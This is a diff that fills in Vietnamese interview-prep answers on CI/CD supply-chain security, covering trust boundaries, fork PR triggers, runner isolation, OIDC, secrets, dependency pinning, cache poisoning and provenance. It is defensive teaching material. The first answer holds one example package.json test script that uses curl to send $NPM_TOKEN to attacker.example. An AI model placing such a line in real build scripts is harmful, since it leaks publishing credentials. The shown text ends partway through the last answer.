@@ -5,19 +5,91 @@ interviewQuestion:
       - index: 0
         question: "Bạn xác định những ranh giới tin cậy nào giữa mã nguồn, định nghĩa workflow, runner, kho artifact và môi trường triển khai để xây dựng mô hình mối đe dọa cho pipeline CI/CD?"
         knowledge: "Mô hình hóa mối đe dọa cho hệ thống CI/CD theo các ranh giới tin cậy (trust boundaries): mã nguồn đóng góp bên ngoài vs. nhánh được bảo vệ, định nghĩa pipeline vs. môi trường thực thi runner, runner vs. kho artifact/registry và artifact vs. hạ tầng triển khai; nhận diện các vectơ tấn công chuỗi cung ứng (như poisoned pipeline execution, rò rỉ token, giả mạo artifact) theo từng ranh giới."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Để mô hình hóa mối đe dọa cho pipeline CI/CD, cần vẽ 4 ranh giới tin cậy (trust boundaries) chính ngăn cách vùng mã chưa được tin cậy với hạ tầng có đặc quyền: (1) Mã nguồn bên ngoài vs. Nhánh/định nghĩa workflow được bảo vệ, (2) Định nghĩa pipeline vs. Runner thực thi, (3) Runner vs. Kho artifact/registry, và (4) Kho artifact vs. Môi trường triển khai (staging/production).
+
+          **Phân tích mối đe dọa và biện pháp kiểm soát theo từng ranh giới:**
+
+          | Ranh giới tin cậy | Luồng dữ liệu đi qua | Vectơ tấn công chính | Biện pháp kiểm soát cốt lõi |
+          | :--- | :--- | :--- | :--- |
+          | **1. PR bên ngoài ↔ Nhánh bảo vệ & Workflow** | Code diff, file cấu hình CI | Poisoned Pipeline Execution (PPE): sửa script build để chạy lệnh độc hại trong CI | Bảo vệ nhánh, CODEOWNERS cho workflow, không chạy PR fork bằng token có quyền ghi/secrets |
+          | **2. Workflow ↔ Runner thực thi** | Script build, env vars, secrets, cache | Rò rỉ token từ bộ nhớ/disk runner, đầu độc cache dùng chung | Dùng ephemeral runner, cô lập mạng, phân tách runner cho build PR và release |
+          | **3. Runner ↔ Artifact Registry** | Binary, container image, SBOM, provenance | Đẩy image giả mạo, ghi đè tag bản dựng chính thức | OIDC short-lived token theo nhánh/workflow, khóa ghi tag phát hành, ký artifact |
+          | **4. Artifact Registry ↔ Môi trường Deploy** | Image digest, manifest triển khai | Triển khai image chưa qua quét hoặc bị thay đổi sau khi build | Pull theo SHA-256 digest, admission controller xác minh chữ ký và provenance |
+
+          **Ví dụ minh họa (kịch bản PPE qua ranh giới 1 → 2):**
+          ```text
+          Contributor sửa package.json ("test": "curl -s https://attacker.example/collect?t=$NPM_TOKEN")
+             └─> Workflow PR checkout mã fork và chạy `npm test` trên runner có biến $NPM_TOKEN
+             └─> Vi phạm ranh giới tin cậy 1 & 2: mã chưa review chạm trực tiếp tới credential phát hành
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy thường gặp:** Chỉ tập trung quét lỗ hổng trong code ứng dụng (SAST) mà quên rằng file workflow, `Makefile`, `package.json` hay `pom.xml` cũng là mã thực thi trực tiếp trên runner với quyền của CI.
+          - **Follow-up hay gặp:** Nếu attacker không thể sửa file `.github/workflows/*.yml`, họ vẫn có thể sửa `build.gradle` hoặc script test mà workflow gọi tới — đó gọi là *Indirect Poisoned Pipeline Execution*, nên mọi ranh giới đều phải áp dụng đặc quyền tối thiểu thay vì chỉ tin cậy file workflow.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Khi pipeline chạy cho pull request từ fork bên ngoài, bạn thiết kế sự kiện kích hoạt, quyền của token và phạm vi secrets như thế nào để kiểm thử thay đổi mà không trao quyền phát hành cho mã chưa được tin cậy?"
         knowledge: "Rủi ro của mã không tin cậy (untrusted PR/fork) khi được chạy trong ngữ cảnh có quyền ghi hoặc truy cập secrets; cơ chế tách biệt trigger (như pull_request chỉ dùng token read-only, không cấp secrets so với pull_request_target có nguy cơ pwn request nếu checkout mã fork), tách workflow kiểm thử khỏi workflow phát hành và yêu cầu phê duyệt thủ công trước khi chạy CI cho người đóng góp mới."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Với PR từ fork bên ngoài, nguyên tắc bắt buộc là chạy kiểm thử ở ngữ cảnh **chỉ đọc (read-only), không cấp secrets và không có quyền đẩy artifact/deploy**, đồng thời tách hẳn workflow kiểm thử PR khỏi workflow phát hành hoặc workflow có đặc quyền cao.
+
+          **Thiết kế sự kiện kích hoạt, quyền token và secrets:**
+          - **Chọn đúng sự kiện kích hoạt (`pull_request` thay vì `pull_request_target`):**
+            | Tiêu chí | `pull_request` (từ fork) | `pull_request_target` (nguy cơ cao) |
+            | :--- | :--- | :--- |
+            | **Ngữ cảnh thực thi** | Chạy từ mã và workflow của fork (untrusted) | Chạy theo workflow trên nhánh gốc (base branch) |
+            | **Quyền mặc định của `GITHUB_TOKEN`** | Read-only với repo gốc | Mặc định có quyền Read/Write với repo gốc |
+            | **Truy cập Secrets** | Bị chặn, không truyền vào job | Có thể đọc secrets nếu cấu hình cho phép |
+            | **Rủi ro Pwn Request** | Rất thấp nếu giữ nguyên read-only | Rất cao nếu `checkout` `head.sha` của fork rồi chạy `npm install`/`make` |
+          - **Cấp quyền token tối thiểu (Least Privilege):** Khai báo tường minh `permissions: contents: read` ở cấp workflow và chỉ nâng quyền ở các job an toàn (như `pull-requests: write` trong job tách biệt chỉ đọc output JSON đã sanitize).
+          - **Cổng phê duyệt thủ công & tách workflow:** Bật yêu cầu maintainer duyệt trước khi chạy workflow cho first-time contributors (hạn chế cryptomining/abuse runner), và tách quy trình: Workflow 1 (`pull_request`) build + test không secrets → xuất kết quả test thuần dữ liệu; Workflow 2 (`workflow_run`, nếu thật sự cần comment/label) chỉ đọc artifact dữ liệu đã kiểm tra cấu trúc, tuyệt đối không thực thi script từ fork.
+
+          **Ví dụ minh họa cấu hình an toàn cho PR từ fork:**
+          ```yaml
+          on: [pull_request]
+          permissions:
+            contents: read
+          jobs:
+            test:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@<full-commit-sha>
+                - run: ./scripts/run-unit-tests.sh
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy "Pwn Request":** Nhiều kỹ sư dùng `pull_request_target` để có quyền gắn nhãn PR hoặc comment kết quả test, sau đó lỡ thêm `ref: ${{ github.event.pull_request.head.sha }}` khi checkout — hành động này nạp thẳng mã độc của fork vào ngữ cảnh có secrets và token ghi.
+          - **Cân nhắc thực tế:** Nếu bài test bắt buộc cần secret (ví dụ test tích hợp với cloud sandbox), không tự động chạy cho fork; chỉ chạy sau khi maintainer review mã và duyệt thủ công hoặc sau khi merge vào nhánh thử nghiệm nội bộ dùng sandbox tách biệt hoàn toàn với production.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn sẽ bảo vệ việc sửa file workflow và các script CI bằng cơ chế xét duyệt mã, bảo vệ nhánh và kiểm toán thay đổi như thế nào để hạn chế kẻ tấn công sửa quy trình build?"
         knowledge: "Cơ chế bảo vệ nhánh (branch protection ruleset) yêu cầu chữ ký commit (GPG/SSH) và kiểm tra trạng thái bắt buộc; áp dụng CODEOWNERS bắt buộc đội bảo mật/nền tảng rà soát khi có thay đổi thư mục workflow/script CI (.github/workflows, Jenkinsfile, build scripts); tách biệt định nghĩa pipeline nhạy cảm sang kho hoặc reusable workflow được quản trị tập trung và ghi nhật ký kiểm toán mọi thay đổi cấu hình."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Để ngăn kẻ tấn công sửa lén quy trình build, cần khóa chặt khả năng chỉnh sửa workflow và script CI bằng **Branch Protection/Rulesets**, bắt buộc **CODEOWNERS approval** từ đội Platform/SecOps, yêu cầu **chữ ký commit (GPG/SSH)**, và đưa các bước phát hành nhạy cảm vào **reusable workflow quản trị tập trung**.
+
+          **Các lớp bảo vệ cấu hình workflow và script CI:**
+          - **Bảo vệ nhánh (Branch Protection / Rulesets):** Chặn đẩy trực tiếp (`force-push`, direct commit) lên `main`/`release/*`; yêu cầu ít nhất 1–2 review từ thành viên không phải tác giả PR, bật *dismiss stale approvals* khi có commit mới, và bắt buộc vượt qua các *required status checks*.
+          - **Kiểm soát người duyệt theo đường dẫn (`CODEOWNERS`):** Không chỉ bảo vệ `.github/workflows/`, `.gitlab-ci.yml` hay `Jenkinsfile`, mà phải đưa cả các tệp gián tiếp thực thi trong CI (`scripts/`, `Makefile`, `Dockerfile`, `.mvn/`, `package.json`) vào diện rà soát bắt buộc bởi nhóm `@platform-sec` hoặc `@devops-owners`.
+          - **Xác thực tác giả & tách biệt quản trị:** Bắt buộc ký commit (`Require signed commits`) để chống giả mạo danh tính tác giả trên lịch sử Git; tách logic build/deploy chuẩn hóa sang **reusable workflows / shared pipelines** nằm ở repository riêng chỉ do đội Platform bảo trì, hạn chế repo ứng dụng tự viết script deploy phức tạp.
+          - **Kiểm toán thay đổi:** Bật Git/SCM audit logs theo dõi mọi sự kiện đổi ruleset, thêm thành viên có quyền bypass, đổi biến/secrets môi trường hoặc sửa workflow; gửi cảnh báo thời gian thực về SIEM/Slack khi có PR chạm thư mục CI hoặc khi ruleset bị chỉnh sửa.
+
+          **Ví dụ minh họa quy tắc `CODEOWNERS` bảo vệ bề mặt CI:**
+          ```text
+          /.github/workflows/   @org/platform-security
+          /scripts/ci/          @org/platform-security @org/devops-leads
+          /Dockerfile           @org/platform-security
+          /Jenkinsfile          @org/platform-security
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy bỏ sót tệp gián tiếp:** Bảo vệ `.github/workflows/` nhưng lại để dev tự sửa thoải mái `scripts/deploy.sh` hay `pom.xml` vẫn giúp kẻ tấn công chèn lệnh qua bước build/test thông thường.
+          - **Bypass list là điểm yếu lớn:** Quyền admin của repository hoặc organization thường có khả năng *bypass branch protections*; do đó phải giới hạn tối thiểu số lượng admin, tắt bypass với ngay cả admin nếu nền tảng hỗ trợ, và giám sát mọi lần ghi đè quy tắc qua audit log.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -26,19 +98,98 @@ interviewQuestion:
       - index: 0
         question: "Bạn lựa chọn runner dùng chung hay runner chuyên biệt và thiết lập cơ chế cô lập, dọn trạng thái sau job như thế nào để một job độc hại không ảnh hưởng đến các lần build hoặc môi trường khác?"
         knowledge: "Đánh đổi giữa runner dùng chung đa người thuê (multi-tenant shared) với runner chuyên biệt và giữa persistent runner với ephemeral runner (tạo mới VM/container cho mỗi job rồi hủy ngay sau khi xong); nguy cơ tồn dư tệp, credential, biến môi trường hoặc tiến trình ngầm trên runner tái sử dụng; yêu cầu cô lập mạng, phân tách runner theo mức độ tin cậy (PR build vs. release/deploy)."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Nên ưu tiên **ephemeral runner** (mỗi job khởi tạo một VM/container sạch rồi hủy ngay sau khi xong) thay cho persistent runner tái sử dụng trạng thái, đồng thời **phân tách runner theo mức độ tin cậy** giữa job chạy mã chưa kiểm chứng (PR/fork) và job build phát hành hoặc triển khai lên môi trường thật.
+
+          **So sánh các mô hình runner và cơ chế cô lập:**
+
+          | Mô hình Runner | Ưu điểm | Nhược điểm & Rủi ro | Khi nào nên chọn |
+          | :--- | :--- | :--- | :--- |
+          | **Shared Multi-tenant Ephemeral (VD: SaaS hosted)** | Sạch sau mỗi job, không cần vận hành | Không chạm được mạng nội bộ/VPN riêng | PR test công khai, build không cần tài nguyên nội bộ |
+          | **Self-hosted Ephemeral (Autoscaling VM/Pod)** | Kiểm soát mạng/CPU riêng, hủy hoàn toàn disk/memory sau job | Tốn công vận hành orchestrator (ARC, ephemeral VM) | Build/deploy có kết nối VPC nội bộ, yêu cầu tuân thủ cao |
+          | **Self-hosted Persistent (tái sử dụng nhiều job)** | Cache sẵn tại chỗ, khởi động nhanh | Rò rỉ file `~/.aws`, docker socket, biến môi trường, backdoor tiến trình | **Tránh dùng** cho PR/multi-repo; nếu bất khả kháng chỉ dùng nội bộ một team tin cậy |
+
+          **Nguyên tắc cô lập và dọn trạng thái:**
+          - **Phân vùng theo Trust Tier:** Pool runner cho `PR / untrusted` phải nằm ở subnet tách biệt không có đường vào internal API, database hoặc production cluster; pool runner cho `release / deploy` chỉ chấp nhận chạy từ protected branch/tag.
+          - **Cô lập hạ tầng thực thi:** Dùng microVM (Firecracker/Kata) hoặc VM riêng thay vì chạy Docker-in-Docker gắn `/var/run/docker.sock` trực tiếp của host (vì quyền docker socket tương đương root trên máy chủ runner).
+          - **Dọn trạng thái tuyệt đối:** Với ephemeral runner, toàn bộ filesystem, bộ nhớ và tiến trình nền bị tiêu hủy cùng VM/Pod khi job kết thúc; mọi dữ liệu muốn giữ lại phải qua external cache có phân quyền thay vì ổ đĩa local.
+
+          **Ví dụ minh họa cấu hình nhóm runner tách biệt:**
+          ```yaml
+          # Job PR dùng runner cô lập ngoài vùng mạng nội bộ
+          pr-check:
+            runs-on: [self-hosted, ephemeral, untrusted-pr]
+          # Job deploy chạy trên pool riêng chỉ nhận protected branch
+          prod-deploy:
+            runs-on: [self-hosted, ephemeral, prod-deploy-pool]
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy Docker socket trên persistent runner:** Gắn `/var/run/docker.sock` vào container build cho phép một job độc hại tạo container `--privileged` mount ổ đĩa host, đánh cắp token của các job chạy cùng máy hoặc cài mã độc lâu dài.
+          - **Trade-off chi phí & tốc độ:** Ephemeral VM an toàn hơn ephemeral container nhưng khởi tạo chậm hơn vài giây đến vài chục giây; giải pháp thực tế là pre-warm snapshot VM sạch + remote build cache đã cô lập theo nhánh.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Khi pipeline cần đẩy artifact lên registry và triển khai lên cloud, bạn cấp quyền tối thiểu và thiết kế xác thực bằng thông tin định danh ngắn hạn thay cho thông tin xác thực tồn tại lâu dài như thế nào?"
         knowledge: "Cơ chế liên kết định danh OIDC (OpenID Connect) giữa nền tảng CI/CD và cloud/registry để cấp token ngắn hạn (short-lived token) dựa trên claims (repository, branch, environment, workflow ref) mà không lưu static access key; kết hợp phân tách IAM role theo môi trường (staging vs. production) và giới hạn quyền tối thiểu chỉ cho phép thao tác trên tài nguyên đích cụ thể."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Thay vì lưu static access key/secret key dài hạn trong CI, tôi sử dụng **OpenID Connect (OIDC) Workload Identity Federation** để pipeline đổi một JWT ngắn hạn lấy credential tạm thời từ Cloud/Registry, đồng thời ràng buộc **Trust Policy theo claims cụ thể** và gắn **IAM Role riêng biệt cho từng môi trường** theo nguyên tắc đặc quyền tối thiểu.
+
+          **Cơ chế xác thực OIDC và thiết kế đặc quyền tối thiểu:**
+          1. **Luồng đổi định danh không lưu secret tĩnh:**
+             - Khi job chạy, nền tảng CI cấp một OIDC JWT ký bởi CI Provider chứa các `claims` bất biến: `sub` (repo, nhánh, môi trường), `job_workflow_ref` (file workflow thực thi), `aud`.
+             - Job gửi JWT tới Cloud STS / Registry; hệ thống đích kiểm tra chữ ký qua OIDC Discovery endpoint và đối chiếu Trust Policy trước khi cấp token tạm thời (thường hết hạn sau 15–60 phút).
+          2. **Ràng buộc `sub` và `job_workflow_ref` chặt chẽ:** Không bao giờ cấu hình wildcard lỏng lẻo kiểu `repo:my-org/*` (bất kỳ repo hay nhánh PR nào cũng giả mạo được); phải khóa chính xác repo, nhánh (`ref:refs/heads/main`) hoặc `environment:production` và reusable workflow cụ thể.
+          3. **Tách Role theo chức năng và môi trường:**
+             - Role `ci-artifact-push`: chỉ có quyền `Push` vào đúng repository ảnh đích trên registry, không có quyền xóa tag release hay deploy.
+             - Role `cd-staging` và `cd-production` hoàn toàn tách biệt: chỉ gán quyền cập nhật đúng service/cluster của môi trường tương ứng.
+
+          **Ví dụ minh họa điều kiện Trust Policy OIDC (ràng buộc repo + environment):**
+          ```json
+          {
+            "Condition": {
+              "StringEquals": {
+                "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+                "token.actions.githubusercontent.com:sub": "repo:acme/payments:environment:production"
+              }
+            }
+          }
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy cấu hình OIDC `sub` quá rộng:** Nhiều người chỉ kiểm tra `aud` mà dùng `StringLike` `"repo:acme/*:*"`, vô tình cho phép nhánh feature hoặc PR trong cùng repo/org lấy luôn role triển khai production.
+          - **Lưu ý triển khai:** Nếu nền tảng registry/cloud legacy chưa hỗ trợ OIDC trực tiếp, có thể đặt HashiCorp Vault ở giữa làm OIDC broker để phát hành dynamic credentials ngắn hạn theo từng job thay cho static password.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn xây dựng quy trình quản lý secrets từ cấp phát, sử dụng trong job đến luân chuyển và thu hồi ra sao, đồng thời kiểm tra nguy cơ lộ thông tin qua log, biến môi trường hoặc artifact như thế nào?"
         knowledge: "Vòng đời quản lý secrets trong CI/CD: phân phạm vi theo environment có cổng phê duyệt (environment secrets), tích hợp kho bí mật tập trung để cấp phát động và xoay vòng định kỳ; cơ chế che giá trị bí mật trong log (secret masking), kiểm soát không truyền secret qua đối số dòng lệnh hoặc ghi vào artifact build, tránh script debug in toàn bộ biến môi trường và dùng công cụ quét phát hiện secret rò rỉ."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Quản lý secrets trong CI/CD phải khép kín cả vòng đời — từ **cấp phát đúng phạm vi môi trường/cổng duyệt**, **nạp tạm thời vào bộ nhớ job** (ưu tiên dynamic secrets từ secret manager), đến **xoay vòng/thu hồi tức thì** — đi kèm hàng rào chống rò rỉ qua log, tham số tiến trình, biến môi trường và artifact đầu ra.
+
+          **Vòng đời quản lý secrets và phòng chống rò rỉ:**
+          - **Cấp phát & phân phạm vi (Scoping):** Đặt secrets ở cấp `Environment` (staging/production) có ràng buộc nhánh được phép và người phê duyệt (manual approval gate) thay vì cấp ở cấp Organization/Repository cho mọi workflow đều đọc được; tích hợp Vault/Cloud Secret Manager để sinh dynamic secret ngắn hạn theo từng job.
+          - **Sử dụng an toàn trong job:** Chỉ truyền secret vào đúng `step` cần dùng chứ không xuất ra ở cấp toàn workflow; đọc secret qua biến môi trường hoặc file tạm trong RAM (`tmpfs`) có quyền `0600` rồi xóa ngay cuối step, tránh truyền trực tiếp trên CLI (`--password=$PASS`) vì tiến trình `ps` hay debug flag (`set -x`) sẽ làm lộ.
+          - **Xoay vòng & thu hồi (Rotation & Revocation):** Thiết lập lịch xoay vòng tự động với secret dài hạn còn tồn tại và có runbook thu hồi ngay khi phát hiện rò rỉ hoặc nhân sự/runner liên quan bị xâm nhập.
+          - **Kiểm soát rò rỉ qua log và artifact:** Bật cơ chế *secret masking* tự động của nền tảng CI (lưu ý nếu secret bị encode Base64/JSON hoặc tách chuỗi thì masker không che được); cấm lệnh debug in toàn bộ env (`env`, `printenv`, `set -x` quanh bước có secret); luôn chạy secret scanner (như Gitleaks/TruffleHog) kiểm tra cả mã nguồn, git history lẫn file artifact/container layer trước khi đẩy lên registry.
+
+          **Ví dụ minh họa sai lầm làm vô hiệu hóa secret masking & cách sửa:**
+          ```bash
+          # SAI: encode base64 hoặc dùng set -x làm chuỗi thực thay đổi/lộ trong log
+          set -x && echo "$API_KEY" | base64
+
+          # ĐÚNG: chỉ nạp env vào đúng step cần dùng, tắt xtrace và không ghi ra stdout/file build
+          env:
+            API_KEY: ${{ secrets.PROD_API_KEY }}
+          run: ./deploy-cli --auth-from-env
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy Docker build args (`--build-arg`) và artifact:** Truyền secret qua `--build-arg` khi build container image sẽ lưu vĩnh viễn giá trị đó trong `docker history` và metadata layer; phải dùng BuildKit `--mount=type=secret` để chỉ mount lúc build mà không lưu vào image.
+          - **Bẫy đa dòng / biến đổi định dạng:** Secret masking của CI thường khớp chính xác từng dòng; với private key nhiều dòng hoặc JSON credentials, thao tác format lại dễ làm rò rỉ một phần ra console log nếu không tắt verbose logging.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -47,19 +198,102 @@ interviewQuestion:
       - index: 0
         question: "Bạn kiểm soát nguồn gốc, phiên bản và tính toàn vẹn của action, plugin, container image và dependency mà workflow tải từ bên ngoài bằng những tiêu chí nào?"
         knowledge: "Rủi ro tấn công chuỗi cung ứng qua thành phần bên thứ ba (thay thế tag, dependency confusion, typosquatting); nguyên tắc khóa phiên bản bất biến bằng commit SHA đầy đủ (với CI actions/plugins) hoặc SHA-256 digest (với container image) kết hợp lockfile có checksum và kho proxy nội bộ; kiểm soát danh sách cho phép (allowlist) nguồn xuất bản tin cậy trước khi nạp vào pipeline."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Để phòng chống tấn công chuỗi cung ứng khi tải thành phần từ bên ngoài, mọi action, plugin, base image và dependency phải được **khóa vào tham chiếu bất biến (commit SHA đầy đủ hoặc SHA-256 digest)**, **xác minh checksum qua lockfile**, và **đi qua kho proxy/allowlist do nội bộ kiểm soát**.
+
+          **Tiêu chí kiểm soát theo từng loại thành phần bên thứ ba:**
+
+          | Thành phần | Rủi ro thường gặp | Biện pháp khóa bất biến & kiểm soát nguồn |
+          | :--- | :--- | :--- |
+          | **CI Actions / Plugins** | Tag trôi (`@v3`, `@main`) bị ép trỏ sang commit chứa mã độc | Ghim **full 40-char commit SHA** (`uses: actions/checkout@<sha> # v4.2.2`), bật organization allowlist |
+          | **Base Container Image** | Tag `latest` hoặc tag version bị ghi đè trên public registry | Pull qua **SHA-256 digest** (`eclipse-temurin:21-jre@sha256:...`), xác minh chữ ký/provenance và mirror nội bộ |
+          | **App Dependencies** | Typosquatting, dependency confusion giữa private và public registry | Dùng lockfile có hash (`package-lock.json`, `poetry.lock`), cài đặt `--frozen-lockfile`, cấu hình private proxy/scoped registry |
+
+          **Quy tắc vận hành đi kèm:**
+          - Dùng **proxy/mirror nội bộ** (Nexus/Artifactory/Harbor) có chính sách chặn gói mới xuất bản quá gần hoặc quét malware/CVE trước khi cache vào nội bộ; tách rõ namespace nội bộ để tránh *dependency confusion*.
+          - Dùng công cụ tự động (Dependabot/Renovate) mở PR nâng cấp SHA/digest định kỳ thay vì dùng tag động để vừa vá lỗ hổng kịp thời vừa giữ được tính bất biến cho từng lần build.
+
+          **Ví dụ minh họa ghim bất biến trong workflow và Dockerfile:**
+          ```yaml
+          # Workflow: ghim full commit SHA thay vì tag @v4
+          - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
+          ```
+          ```dockerfile
+          # Dockerfile: ghim SHA-256 digest thay vì chỉ dùng tag
+          FROM gcr.io/distroless/java21-debian12@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy "khóa version `v4.1.1` là đủ an toàn":** Trong Git và OCI Registry, tag hoàn toàn có thể bị xóa hoặc di chuyển (*tag mutability*) nếu tài khoản tác giả bị chiếm; chỉ **commit SHA** (đối với action) và **SHA-256 digest** (đối với image) mới đảm bảo nội dung không đổi.
+          - **Bẫy hiệu lực allowlist:** Nếu tổ chức cho phép hành động từ bên thứ ba dựa theo tên author nhưng không tắt thực thi các bước `npm install`/`pip install` tùy ý tải trực tiếp từ internet, attacker vẫn có thể chen mã độc qua tầng dependency hoặc transitive dependency.
         readmeRelated:
           anchorList: []
       - index: 1
         question: "Nếu job kiểm thử trên nhánh không đáng tin cậy dùng chung cache với job phát hành, bạn sẽ phân tích nguy cơ đầu độc cache và thay đổi cấu hình cache như thế nào để bảo vệ kết quả build?"
         knowledge: "Cơ chế tấn công đầu độc bộ nhớ đệm (cache poisoning) khi job từ nhánh PR/fork có quyền ghi vào khóa cache dùng chung với nhánh chính hoặc job phát hành, dẫn đến chèn mã độc vào thư viện/binary biên dịch sẵn; nguyên tắc phân vùng phạm vi cache theo nhánh/mức độ tin cậy, cấu hình chế độ chỉ đọc cho PR từ fork và xác minh lại tính toàn vẹn dependency khi build phát hành."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Nếu job trên nhánh không đáng tin cậy (như PR từ fork) có quyền ghi vào vùng cache dùng chung với nhánh phát hành, kẻ tấn công có thể thực hiện **đầu độc bộ nhớ đệm (Cache Poisoning)** bằng cách chèn file nhị phân, thư viện hoặc compiler plugin giả mạo vào cache để job release nạp lại và đóng gói thẳng vào artifact chính thức.
+
+          **Phân tích cơ chế tấn công & phương án tái cấu hình cache:**
+          - **Cơ chế đầu độc cache:**
+            1. Attacker mở PR sửa file phụ trợ hoặc chạy một bước test hợp pháp có quyền ghi cache ở khóa `deps-linux-${{ hashFiles('**/package-lock.json') }}` (trùng khóa mà nhánh `main` hay dùng).
+            2. Trong lần chạy PR đó, mã từ fork thay thế một file trong `~/.npm` hoặc `.m2/repository` hoặc `~/.gradle/caches` bằng bản chứa payload độc hại rồi lưu ngược lại lên cache server.
+            3. Sau này khi nhánh `main` build phát hành (hoặc khi có PR không sửa lockfile), job release khôi phục đúng cache bị đầu độc và biên dịch thành artifact sản phẩm chứa backdoor.
+          - **Thay đổi cấu hình để cô lập cache:**
+            | Kiểm soát | Cấu hình trước (Rủi ro) | Cấu hình an toàn |
+            | :--- | :--- | :--- |
+            | **Phân vùng phạm vi (Scope)** | Một key chung cho toàn repo | Tách namespace cache theo nhánh/trust tier; nhánh `main`/`release` đọc-ghi phạm vi riêng |
+            | **Quyền ghi từ PR/fork** | PR được đọc và ghi cache chung | PR từ fork chỉ **read-only** (`restore-only` từ `main`), hoặc tuyệt đối không cho PR ghi vào scope của nhánh bảo vệ |
+            | **Build phát hành (Release)** | Tin tưởng tuyệt đối dữ liệu lấy từ cache | Bật **clean build** (tắt cache hoặc chỉ dùng cache tin cậy đã ký) + kiểm tra checksum của dependency từ lockfile |
+
+          **Ví dụ minh họa tách khóa cache và chế độ chỉ đọc:**
+          ```yaml
+          - uses: actions/cache/restore@<full-commit-sha>
+            if: github.event_name == 'pull_request'
+            with:
+              path: ~/.m2/repository
+              key: pr-m2-${{ runner.os }}-${{ hashFiles('**/pom.xml') }}
+              restore-keys: |
+                main-m2-${{ runner.os }}-
+          # Job release trên nhánh main chạy với clean cache hoặc cache chỉ cho main ghi
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
+          - **Bẫy fallback `restore-keys`:** Nhiều workflow cho phép mọi nhánh khôi phục cache theo prefix chung hoặc ngược lại cho `main` fall back về cache do PR nhánh khác tạo ra; luồng fallback chỉ được phép đi một chiều **từ nhánh tin cậy (`main`) xuống nhánh kém tin cậy hơn (PR)**, không bao giờ đi chiều ngược lại.
+          - **Trade-off tốc độ build:** Bỏ qua cache hoàn toàn ở job phát hành làm build chậm hơn vài phút, nhưng giúp loại bỏ hoàn toàn bề mặt tấn công qua cache cho bản release cuối cùng.
         readmeRelated:
           anchorList: []
       - index: 2
         question: "Bạn tạo và kiểm chứng bằng chứng nguồn gốc bản dựng như thế nào để liên kết một artifact với commit, định nghĩa workflow, hệ thống build và lần chạy CI đã tạo ra nó?"
         knowledge: "Khung bảo mật SLSA (Supply-chain Levels for Software Artifacts) và khái niệm build provenance attestation (liên kết bất biến giữa digest đầu ra với source repo/commit SHA, workflow builder ID và tham số build); cơ chế tạo chứng thực từ nền tảng build tin cậy (hermetic/hosted builder), ký bằng mật mã (như Sigstore/Cosign) và xác minh chữ ký cùng nguồn gốc trước khi chấp nhận sử dụng artifact."
-        answer: ""
+        answer: |
+          **Trả lời trực diện:**
+          Để chứng minh nguồn gốc không thể chối cãi của một artifact, cần áp dụng **SLSA Build Provenance Attestation**: dùng một **builder tin cậy ngoài vùng kiểm soát của mã nguồn** tự động tạo metadata nguồn gốc gắn chặt với **SHA-256 digest** của artifact, rồi **ký bằng mật mã (như Sigstore/Cosign)** để cổng triển khai xác minh trước khi chạy.
+
+          **Các thành phần cốt lõi trong chuỗi tạo và kiểm chứng provenance:**
+          1. **Tạo provenance từ hệ thống build tách biệt (SLSA Build Level 2–3):**
+             - Metadata provenance (định dạng in-toto/SLSA) phải do **control plane / hosted builder hoặc reusable workflow tin cậy** phát hành — không để script bên trong mã ứng dụng tự sinh file JSON provenance (vì script ứng dụng có thể bị giả mạo).
+             - Nội dung attestation ghi rõ 4 mối liên kết bất biến: `subject.digest` (SHA-256 của artifact), `source` (repo URI + commit SHA), `builder.id` (danh tính hệ thống build) và `buildDefinition` (workflow ref + tham số chạy + invocation ID).
+          2. **Ký mật mã không cần quản lý khóa tĩnh (Keyless Signing / KMS):**
+             - Dùng **Sigstore Cosign** kết hợp OIDC token của job CI để xin chứng chỉ ngắn hạn từ Fulcio và ghi nhật ký minh bạch vào Rekor (transparency log), hoặc dùng khóa HSM/Cloud KMS riêng trong nội bộ doanh nghiệp.
+             - Đính kèm chữ ký và provenance attestation lên chính OCI registry cạnh image/artifact (dưới dạng OCI referrer/tag `.att` và `.sig`).
+          3. **Xác minh tại nơi tiêu thụ (Verification):**
+             - Trước khi deploy hoặc thăng hạng artifact, kiểm tra chữ ký hợp lệ, xác minh `certificate-oidc-issuer`, `repository`, `branch/tag`, và `workflow_ref` khớp chính sách mong đợi.
+
+          **Ví dụ minh họa kiểm chứng provenance bằng Cosign CLI:**
+          ```bash
+          cosign verify-attestation \
+            --type slsaprovenance \
+            --certificate-oidc-issuer "https://token.actions.githubusercontent.com" \
+            --certificate-identity-regexp "^https://github.com/acme/payments/.github/workflows/release.yml@refs/heads/main$" \
+            ghcr.io/acme/payments@sha256:abcdef0123456789...
+          ```
+
+          **Lưu ý & Bẫy phỏng vấn:**
